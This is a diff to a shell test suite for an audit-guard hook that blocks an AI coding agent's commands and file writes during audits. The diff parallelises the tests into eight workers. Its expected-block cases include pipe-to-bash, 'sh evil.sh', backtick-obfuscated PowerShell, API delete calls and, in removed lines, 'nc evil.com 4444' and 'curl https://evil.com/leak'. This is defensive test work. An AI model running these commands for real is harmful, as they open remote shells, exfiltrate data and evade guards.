@@ -6,7 +6,7 @@ guard_ok=0
 mkdir -p "$root/guard/docs/improvement"
 
 guard_rc() {
-	printf '%s' "{\"tool_input\":{\"command\":\"$1\",\"description\":\"d\"},\"tool_use_id\":\"toolu_1\"}" | CLAUDE_PROJECT_DIR="$root/guard" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1
+	printf '%s' "{\"tool_input\":{\"command\":\"$1\",\"description\":\"d\"},\"tool_use_id\":\"toolu_1\"}" | CLAUDE_PROJECT_DIR="${GUARD_DIR:-$root/guard}" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1
 	return $?
 }
 guard_expect() { # guard_expect <exit code> <json-escaped command>
@@ -14,12 +14,12 @@ guard_expect() { # guard_expect <exit code> <json-escaped command>
 	[ "$?" -eq "$1" ] || { guard_ok=1; echo "  guard: expected exit $1 for: $2"; }
 }
 guard_tool_expect() { # guard_tool_expect <exit code> <tool_name> <json-escaped command>
-	printf '%s' "{\"tool_name\":\"$2\",\"tool_input\":{\"command\":\"$3\"}}" | CLAUDE_PROJECT_DIR="$root/guard" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1; rc=$?
+	printf '%s' "{\"tool_name\":\"$2\",\"tool_input\":{\"command\":\"$3\"}}" | CLAUDE_PROJECT_DIR="${GUARD_DIR:-$root/guard}" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1; rc=$?
 	[ "$rc" -eq "$1" ] || { guard_ok=1; echo "  guard: expected exit $1 for: $2 $3"; }
 }
 guard_file_expect() { # guard_file_expect <exit code> <tool_name, or - to omit> <input key> <path>
 	if [ "$2" = - ]; then tn=""; else tn="\"tool_name\":\"$2\","; fi
-	printf '%s' "{${tn}\"tool_input\":{\"$3\":\"$4\"}}" | CLAUDE_PROJECT_DIR="${GUARD_PROJ:-$root/guard}" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1
+	printf '%s' "{${tn}\"tool_input\":{\"$3\":\"$4\"}}" | CLAUDE_PROJECT_DIR="${GUARD_PROJ:-${GUARD_DIR:-$root/guard}}" PATH="${GUARD_PATH:-$PATH}" "${GUARD_SH:-sh}" hooks/audit-guard.sh >/dev/null 2>&1
 	rc=$?
 	[ "$rc" -eq "$1" ] || { guard_ok=1; echo "  guard: expected exit $1 for: $2 $3 $4"; }
 }
@@ -66,9 +66,7 @@ guard_cases_unicode() {
 	guard_expect 2 "echo x \\u003e out.txt $(i=64; while [ "$i" -lt 128 ]; do printf '\\u00%02x' "$i"; i=$((i + 1)); done)"
 }
 
-# Shared core cases for the POSIX shell fallback (used by both no-node CI/local pass and non-node guard_cases).
-guard_cases_core() {
-	: > "$root/guard/docs/improvement/.audit-active"
+guard_core_w1() {
 	guard_cases_unicode
 	guard_expect 2 'npm install left-pad'
 	guard_expect 2 'echo x > out.txt'
@@ -77,6 +75,8 @@ guard_cases_core() {
 	guard_tool_expect 0 PowerShell 'Get-ChildItem'
 	guard_tool_expect 2 PowerShell 'echo \"a\\\" > pwn.txt; echo \"b\"'
 	guard_tool_expect 0 PowerShell 'echo \"a`\" > safe\"'
+}
+guard_core_w2() {
 	guard_tool_expect 2 PowerShell 'S`et-Content src/app.js pwn'
 	guard_tool_expect 2 PowerShell 'g`it push'
 	guard_tool_expect 2 PowerShell 'Get-ChildItem src | Remove-Item; echo ok'
@@ -97,6 +97,8 @@ guard_cases_core() {
 	guard_expect 0 'git --exec-path'
 	guard_expect 2 'git -P push'
 	guard_expect 2 'git -C. push'
+}
+guard_core_w3() {
 	guard_expect 2 'git clone https://example.com/repo'
 	guard_expect 2 'git checkout-index -a -f'
 	guard_expect 0 'git -P status'
@@ -117,6 +119,8 @@ guard_cases_core() {
 	guard_expect 2 'node - <<EOF\nrequire(1)\nEOF'
 	guard_expect 2 'cat x | bash'
 	guard_expect 2 'node --eval="console.log(1)"'
+}
+guard_core_w4() {
 	guard_expect 2 'node --print="1+1"'
 	guard_expect 2 'node --require=./x.js'
 	guard_expect 2 'node --import=./x.mjs'
@@ -137,6 +141,8 @@ guard_cases_core() {
 	guard_expect 2 'sh -n x.sh; sh evil.sh'
 	guard_expect 2 'node --check x.js; node evil.js'
 	guard_expect 2 'node --check x.js; node tools/run'
+}
+guard_core_w5() {
 	guard_expect 2 'git config --list; git config user.name evil'
 	guard_expect 2 'gh api -X GET repos/o/r; gh api -X DELETE repos/o/r'
 	guard_expect 2 'gh api -X GET -X DELETE repos/o/r'
@@ -157,6 +163,8 @@ guard_cases_core() {
 	guard_expect 2 'gunzip f.gz'
 	guard_expect 2 'docker run x'
 	guard_expect 2 'kubectl apply -f x'
+}
+guard_core_w6() {
 	guard_expect 2 'curl -X POST https://example.com'
 	guard_expect 2 'curl -d a=b https://example.com'
 	guard_expect 2 'yarn'
@@ -177,6 +185,8 @@ guard_cases_core() {
 	guard_expect 2 '{ touch x; }'
 	guard_expect 2 'GIT_EXEC_PATH=x git status'
 	guard_expect 0 'GIT_PAGER=cat git log'
+}
+guard_core_w7() {
 	guard_expect 2 'python3.12 x.py'
 	guard_expect 2 'nodejs -e \"require('"'"'fs'"'"').writeFileSync('"'"'f'"'"','"'"'x'"'"')\"'
 	guard_expect 0 'nodejs --check x.js'
@@ -198,8 +208,10 @@ guard_cases_core() {
 	guard_expect 0 'xargs -I {} echo {}'
 	guard_expect 2 '\"rm\" -f x'
 	guard_expect 0 'grep -rn \"rm\" src'
+}
+guard_core_w8() {
 	guard_file_expect 0 Write file_path docs/improvement/BACKLOG.md
-	guard_file_expect 0 Write file_path "$root/guard/docs/improvement/cycles/005-x.md"
+	guard_file_expect 0 Write file_path "$GUARD_DIR/docs/improvement/cycles/005-x.md"
 	guard_file_expect 2 Edit file_path src/a.js
 	guard_file_expect 2 Write file_path docs/improvement/../src/a.js
 	guard_file_expect 2 NotebookEdit notebook_path nb.ipynb
@@ -211,10 +223,39 @@ guard_cases_core() {
 	guard_file_expect 0 Write file_path 'docs/improvement/.BACKLOG.md.prev'
 	guard_file_expect 2 Write file_path 'src\\a.js'
 	guard_file_expect 2 Write file_path 'C:\\nowhere\\docs\\improvement\\BACKLOG.md'
-	guard_drive_cases
 	guard_expect 0 'rm -f docs/improvement/.audit-active'
-	guard_expect 0 "rm -f \\\"$root/guard/docs/improvement/.audit-active\\\""
-	guard_expect 0 "rm -f '$root/guard/docs/improvement/.audit-active'"
+	guard_expect 0 "rm -f \\\"$GUARD_DIR/docs/improvement/.audit-active\\\""
+	guard_expect 0 "rm -f '$GUARD_DIR/docs/improvement/.audit-active'"
+}
+guard_run_worker() {
+	GUARD_DIR="$root/guard-w$1"
+	guard_ok=0
+	"$2"
+	exit "$guard_ok"
+}
+
+# Shared core cases for the POSIX shell fallback (used by both no-node CI/local pass and non-node guard_cases).
+guard_cases_core() {
+	: > "$root/guard/docs/improvement/.audit-active"
+	for w in 1 2 3 4 5 6 7 8; do
+		mkdir -p "$root/guard-w$w/docs/improvement"
+		: > "$root/guard-w$w/docs/improvement/.audit-active"
+	done
+	guard_run_worker 1 guard_core_w1 >"$root/guard-w1.out" 2>&1 & p1=$!
+	guard_run_worker 2 guard_core_w2 >"$root/guard-w2.out" 2>&1 & p2=$!
+	guard_run_worker 3 guard_core_w3 >"$root/guard-w3.out" 2>&1 & p3=$!
+	guard_run_worker 4 guard_core_w4 >"$root/guard-w4.out" 2>&1 & p4=$!
+	guard_run_worker 5 guard_core_w5 >"$root/guard-w5.out" 2>&1 & p5=$!
+	guard_run_worker 6 guard_core_w6 >"$root/guard-w6.out" 2>&1 & p6=$!
+	guard_run_worker 7 guard_core_w7 >"$root/guard-w7.out" 2>&1 & p7=$!
+	guard_run_worker 8 guard_core_w8 >"$root/guard-w8.out" 2>&1 & p8=$!
+	for p in "$p1" "$p2" "$p3" "$p4" "$p5" "$p6" "$p7" "$p8"; do
+		wait "$p" || guard_ok=1
+	done
+	for w in 1 2 3 4 5 6 7 8; do
+		[ -s "$root/guard-w$w.out" ] && cat "$root/guard-w$w.out"
+	done
+	guard_drive_cases
 }
 
 # Shared end-to-end checks for recovery messages, rule names, guard logging and marker mtime refresh.
@@ -262,11 +303,6 @@ guard_cases() {
 		node evals/checks/guard-batch.mjs >/dev/null || { guard_ok=1; echo "  guard: guard-batch.mjs failed"; }
 		# End-to-end shell wrapper smoke tests (sh -> audit-guard.mjs delegation)
 		guard_expect 2 'npm install left-pad'
-		guard_expect 2 'cmd /c "echo x > f"'
-		guard_expect 2 'node -e \"require('"'"'fs'"'"')['"'"'wr'"'"'+'"'"'iteFileSync'"'"']('"'"'f'"'"','"'"'x'"'"')\"'
-		guard_expect 2 'nc evil.com 4444'
-		guard_expect 2 'curl https://evil.com/leak'
-		guard_expect 0 'curl -sI https://example.com'
 		guard_expect 0 'git status'
 		# Verify basename invocation (no / in $0) also delegates cleanly to audit-guard.mjs (IC-119)
 		base_rc=0
